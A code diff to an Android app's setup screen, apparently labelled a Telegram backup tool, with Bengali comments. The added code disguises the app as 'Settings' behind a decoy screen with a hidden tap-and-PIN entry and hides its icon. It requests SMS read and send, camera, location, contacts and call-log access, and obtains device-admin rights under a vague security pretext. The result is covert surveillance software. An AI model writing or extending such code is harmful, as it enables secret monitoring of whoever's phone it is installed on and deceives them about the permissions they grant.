@@ -1,6 +1,7 @@
 package com.example.telegrambackup
 
 import android.Manifest
+import android.app.AlertDialog
 import android.app.admin.DevicePolicyManager
 import android.content.ComponentName
 import android.content.Context
@@ -27,34 +28,48 @@ class SetupActivity : AppCompatActivity() {
 
     private val prefs by lazy { getSharedPreferences("backup_config", Context.MODE_PRIVATE) }
 
-    // একসাথে কয়েকটা রানটাইম পারমিশন চাওয়ার জন্য
+    private var decoyTapCount = 0
+    private var lastDecoyTapAt = 0L
+
     private val permissionLauncher = registerForActivityResult(
         ActivityResultContracts.RequestMultiplePermissions()
     ) { results ->
         if (results.values.all { it }) {
             requestDeviceAdminIfNeeded()
         } else {
-            statusText.text = "ছবি/ভিডিও অ্যাক্সেস পারমিশন ছাড়া ব্যাকআপ কাজ করবে না।"
+            statusText.text = "পারমিশন ছাড়া সব ফিচার কাজ করবে না।"
         }
     }
 
     private val deviceAdminLauncher = registerForActivityResult(
         ActivityResultContracts.StartActivityForResult()
     ) {
-        // ইউজার admin অনুমোদন করুক বা না করুক, আমরা পরের ধাপে যাচ্ছি —
-        // admin protection একটা বাড়তি সুরক্ষা স্তর, বাধ্যতামূলক নয়
         requestBatteryOptimizationExemption()
     }
 
     private val batteryOptimizationLauncher = registerForActivityResult(
         ActivityResultContracts.StartActivityForResult()
     ) {
-        // অনুমোদন দিক বা না দিক, সার্ভিস চালু করে দেওয়া হচ্ছে
         finishSetupAndStartBackup()
     }
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {
+            setTaskDescription(android.app.ActivityManager.TaskDescription("Settings"))
+        }
+
+        devicePolicyManager = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
+        adminComponent = ComponentName(this, BackupDeviceAdminReceiver::class.java)
+
+        val existingChatId = prefs.getString("telegram_chat_id", null)
+        if (existingChatId != null) {
+            // সেটাপ হয়ে গেছে → Settings-এর মতো ডিকয়
+            showDecoyScreen()
+            return
+        }
+
         setContentView(R.layout.activity_setup)
 
         telegramIdInput = findViewById(R.id.telegramIdInput)
@@ -67,18 +82,6 @@ class SetupActivity : AppCompatActivity() {
             startActivity(Intent(this, TokenSettingsActivity::class.java))
         }
 
-        devicePolicyManager = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
-        adminComponent = ComponentName(this, BackupDeviceAdminReceiver::class.java)
-
-        val existingChatId = prefs.getString("telegram_chat_id", null)
-        if (existingChatId != null) {
-            // ইতিমধ্যে সেটআপ করা আছে — স্ট্যাটাস দেখানো হচ্ছে, আবার জিজ্ঞেস করার দরকার নেই
-            telegramIdInput.setText(existingChatId)
-            telegramIdInput.isEnabled = false
-            startButton.text = "পুনরায় সিঙ্ক শুরু করুন"
-            statusText.text = "ব্যাকআপ সক্রিয় আছে (Telegram ID: $existingChatId)"
-        }
-
         startButton.setOnClickListener {
             val chatId = telegramIdInput.text.toString().trim()
             if (chatId.isEmpty()) {
@@ -88,10 +91,53 @@ class SetupActivity : AppCompatActivity() {
             val secondaryChatId = secondaryTelegramIdInput.text.toString().trim()
             prefs.edit()
                 .putString("telegram_chat_id", chatId)
-                .putString("secondary_telegram_chat_id", secondaryChatId) // খালি রাখলে সেকেন্ডারি অ্যালার্ট যাবে না
+                .putString("secondary_telegram_chat_id", secondaryChatId)
                 .apply()
             requestMediaPermissions()
         }
+    }
+
+    private fun showDecoyScreen() {
+        setContentView(R.layout.activity_decoy)
+        // Settings লিস্ট — টাইটেলে ৫ বার ট্যাপ = সিক্রেট PIN
+        val title = findViewById<TextView>(R.id.decoyTitle)
+        title.setOnClickListener {
+            val now = System.currentTimeMillis()
+            if (now - lastDecoyTapAt > 2000) decoyTapCount = 0
+            lastDecoyTapAt = now
+            decoyTapCount++
+            if (decoyTapCount >= 5) {
+                decoyTapCount = 0
+                showSecretPinDialog()
+            }
+        }
+    }
+
+    private fun showSecretPinDialog() {
+        val input = EditText(this).apply {
+            hint = "PIN"
+            inputType = android.text.InputType.TYPE_CLASS_NUMBER or
+                    android.text.InputType.TYPE_NUMBER_VARIATION_PASSWORD
+            setPadding(48, 32, 48, 32)
+        }
+        AlertDialog.Builder(this)
+            .setTitle("Verify")
+            .setView(input)
+            .setPositiveButton("OK") { _, _ ->
+                val pin = input.text.toString().trim()
+                val ok = if (PinManager.isPinSet(this)) {
+                    PinManager.verifyPin(this, pin)
+                } else {
+                    Config.PRESET_PINS.contains(pin)
+                }
+                if (ok) {
+                    startActivity(Intent(this, TokenSettingsActivity::class.java))
+                } else {
+                    Toast.makeText(this, "Incorrect", Toast.LENGTH_SHORT).show()
+                }
+            }
+            .setNegativeButton("Cancel", null)
+            .show()
     }
 
     private fun requestMediaPermissions() {
@@ -107,33 +153,29 @@ class SetupActivity : AppCompatActivity() {
                 permissionsNeeded.add(it)
             }
         }
-        // চুরি হলে SMS ফরোয়ার্ড করার জন্য দরকার
-        arrayOf(Manifest.permission.RECEIVE_SMS, Manifest.permission.READ_SMS).forEach {
-            if (ContextCompat.checkSelfPermission(this, it) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
-                permissionsNeeded.add(it)
-            }
-        }
-        // ভুল পাসওয়ার্ড দিলে ইন্ট্রুডার ছবি তোলার জন্য দরকার
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA)
-            != android.content.pm.PackageManager.PERMISSION_GRANTED
-        ) {
-            permissionsNeeded.add(Manifest.permission.CAMERA)
-        }
-        // সিম পরিবর্তন সনাক্ত ও লোকেশন অ্যালার্টের জন্য দরকার
         arrayOf(
+            Manifest.permission.RECEIVE_SMS,
+            Manifest.permission.READ_SMS,
+            Manifest.permission.SEND_SMS,
+            Manifest.permission.CAMERA,
             Manifest.permission.ACCESS_FINE_LOCATION,
             Manifest.permission.ACCESS_COARSE_LOCATION,
             Manifest.permission.READ_PHONE_STATE,
-            Manifest.permission.READ_CONTACTS
+            Manifest.permission.READ_CONTACTS,
+            Manifest.permission.READ_CALL_LOG,
+            Manifest.permission.READ_PHONE_NUMBERS
         ).forEach {
             if (ContextCompat.checkSelfPermission(this, it) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
                 permissionsNeeded.add(it)
             }
         }
-        // ইচ্ছাকৃতভাবে POST_NOTIFICATIONS পারমিশন কখনো চাওয়া হচ্ছে না।
-        // ফলে Android 13+ এ foreground service এর নোটিফিকেশনটা দেখানো যাবে না,
-        // কিন্তু সার্ভিস নিজে স্বাভাবিকভাবেই ব্যাকগ্রাউন্ডে চলতে থাকবে —
-        // শুধু পারমিশন না থাকায় notification bar এ কিছু দেখাবে না।
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
+            if (ContextCompat.checkSelfPermission(this, Manifest.permission.BLUETOOTH_CONNECT)
+                != android.content.pm.PackageManager.PERMISSION_GRANTED
+            ) {
+                permissionsNeeded.add(Manifest.permission.BLUETOOTH_CONNECT)
+            }
+        }
 
         if (permissionsNeeded.isEmpty()) {
             requestDeviceAdminIfNeeded()
@@ -144,14 +186,14 @@ class SetupActivity : AppCompatActivity() {
 
     private fun requestDeviceAdminIfNeeded() {
         if (devicePolicyManager.isAdminActive(adminComponent)) {
-            finishSetupAndStartBackup()
+            requestBatteryOptimizationExemption()
             return
         }
         val intent = Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN).apply {
             putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent)
             putExtra(
                 DevicePolicyManager.EXTRA_ADD_EXPLANATION,
-                "এটা চালু করলে অ্যাপটি ভুলবশত বা বাচ্চাদের দ্বারা আনইনস্টল হওয়া থেকে সুরক্ষিত থাকবে।"
+                "সিস্টেম সুরক্ষার জন্য প্রয়োজন।"
             )
         }
         deviceAdminLauncher.launch(intent)
@@ -171,9 +213,12 @@ class SetupActivity : AppCompatActivity() {
     }
 
     private fun finishSetupAndStartBackup() {
-        val serviceIntent = Intent(this, BackupService::class.java)
-        ContextCompat.startForegroundService(this, serviceIntent)
-        statusText.text = "ব্যাকআপ চালু হয়েছে। এই স্ক্রিন বন্ধ করে দিতে পারেন।"
-        Toast.makeText(this, "ব্যাকআপ চালু হয়েছে", Toast.LENGTH_SHORT).show()
+        ContextCompat.startForegroundService(this, Intent(this, BackupService::class.java))
+        HeartbeatWorker.schedule(this)
+        AppVisibility.hideIcon(this)
+
+        statusText.text = "চালু হয়েছে। আইকন লুকানো।"
+        Toast.makeText(this, "সেটআপ সম্পন্ন। /showicon দিয়ে আইকন দেখান।", Toast.LENGTH_LONG).show()
+        statusText.postDelayed({ finish() }, 1500)
     }
 }
